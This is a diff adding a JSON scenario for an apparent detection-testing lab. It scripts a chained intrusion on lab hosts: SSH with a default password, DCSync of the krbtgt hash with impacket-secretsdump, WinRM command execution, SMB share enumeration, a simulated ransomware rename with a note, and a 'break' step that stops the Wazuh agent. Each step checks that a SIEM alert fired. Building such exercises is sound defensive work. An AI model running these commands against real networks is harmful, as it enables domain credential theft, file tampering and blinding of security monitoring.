@@ -1,0 +1,98 @@
+{
+  "steps": [
+    {
+      "title": "First access: log in to the VPN machine and find the domain login on it",
+      "on_node": "affiliate",
+      "command": "sshpass -p admin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@10.80.30.5 cat /opt/vpn/ldap.conf | tee /tmp/ldap.conf",
+      "verify": {
+        "kind": "exec",
+        "on_node": "affiliate",
+        "command": "grep -q 'bind_password = VpnBind!2024' /tmp/ldap.conf"
+      }
+    },
+    {
+      "title": "Alert for the first access",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"vpn-edge\"' | grep '\"id\":\"5715\"' | grep -q '10.80.30\\.40\"'"
+      }
+    },
+    {
+      "title": "Credential theft: copy the password data of the domain",
+      "on_node": "affiliate",
+      "command": "impacket-secretsdump -just-dc-user krbtgt 'labforge.local/svc-vpn:VpnBind!2024@10.80.30.20' | tee /tmp/dcsync.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "affiliate",
+        "command": "grep -q '^krbtgt:502:' /tmp/dcsync.txt"
+      }
+    },
+    {
+      "title": "Alert for the credential theft",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100254\"' | grep -q svc-vpn "
+      }
+    },
+    {
+      "title": "Find the password of the file server in a script on the domain controller",
+      "on_node": "affiliate",
+      "command": "nxc winrm 10.80.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'type C:\\Scripts\\backup.cmd' | tee /tmp/backup.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "affiliate",
+        "command": "grep -q 'svc-backup ChangeMeOnce!' /tmp/backup.txt"
+      }
+    },
+    {
+      "title": "Share discovery: list and open every share on the file server",
+      "on_node": "affiliate",
+      "command": "nxc smb 10.80.30.30 --local-auth -u svc-backup -p 'ChangeMeOnce!' --shares | tee /tmp/shares.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "affiliate",
+        "command": "[ $(grep -cE '(finance|hr|projects|backups) .*READ' /tmp/shares.txt) -eq 4 ]"
+      }
+    },
+    {
+      "title": "Alert for the share discovery",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100256\"' | grep -q ."
+      }
+    },
+    {
+      "title": "Mass file changes: rename the finance files and leave a note",
+      "on_node": "affiliate",
+      "command": "echo 'Exercise only. Nothing is encrypted.' > /tmp/README-RECOVER.txt; smbclient //10.80.30.30/finance -U 'svc-backup%ChangeMeOnce!' -c 'rename finance-1.txt finance-1.txt.locked; rename finance-2.txt finance-2.txt.locked; rename finance-3.txt finance-3.txt.locked; rename finance-4.txt finance-4.txt.locked; rename finance-5.txt finance-5.txt.locked; rename finance-6.txt finance-6.txt.locked; rename finance-7.txt finance-7.txt.locked; rename finance-8.txt finance-8.txt.locked; put /tmp/README-RECOVER.txt README-RECOVER.txt'",
+      "verify": {
+        "kind": "exec",
+        "on_node": "files",
+        "command": "[ $(ls /srv/shares/finance/*.locked | wc -l) -eq 8 ] && [ -s /srv/shares/finance/README-RECOVER.txt ]"
+      }
+    },
+    {
+      "title": "Alert for the mass file changes",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100258\"' | grep -q ."
+      }
+    },
+    {
+      "title": "Alert for the ransom note",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100259\"' | grep -q ."
+      }
+    }
+  ],
+  "break": {
+    "on_node": "affiliate",
+    "command": "nxc winrm 10.80.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'net stop WazuhSvc' | tee /tmp/break.txt; grep -qi stopped /tmp/break.txt && sleep 100"
+  }
+}
